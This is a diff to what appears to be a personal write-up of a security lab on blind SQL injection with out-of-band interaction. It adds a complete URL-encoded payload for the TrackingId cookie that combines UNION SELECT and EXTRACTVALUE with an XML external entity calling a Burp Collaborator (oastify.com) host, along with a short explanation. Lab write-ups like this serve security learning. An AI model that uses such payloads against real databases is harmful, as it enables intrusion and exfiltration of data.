@@ -131,15 +131,20 @@ save the link in note .
 
 
 
-now we need to create the query to sending to database and response will return to burp collaborator .
+now we need to create the query to sending to database and response will return to burp collaborator. 
+
+
+query will be as following:
+
+TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//nf6cm0ce59rcbmazznh3uosmyd46s1gq.oastify.com/">+%25remote%3b]>'),'/l')+FROM+dual--
+
+
+
+- explain: first break query with ' then use union select to collect and merge the results from the SELECT query with another query that is obtained
 
 
 
 
 
 
-
-
-
-
-
+note don't forget to add collaborator link in this query . 
